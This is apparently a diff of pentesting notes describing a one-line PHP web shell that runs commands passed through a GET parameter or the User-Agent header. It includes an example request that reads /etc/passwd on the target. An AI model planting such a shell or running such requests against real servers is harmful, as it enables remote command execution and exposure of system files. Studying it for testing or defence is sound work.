@@ -22,8 +22,8 @@
 * create php file using 'system' function for commands passed through GET parameters:
 * * 1 line script
 * * <?php and ?> to open and close
-* * * //<?php system($_GET['cmd']);?>//
-* * * //<?php system($_SERVER['HTTP_USER_AGENT'])?>//
+* * * system($_GET['cmd']);
+* * * php system($_SERVER['HTTP_USER_AGENT'])
 
 "[IP]/file.php?cmd=cat%20/etc/passwd"
 
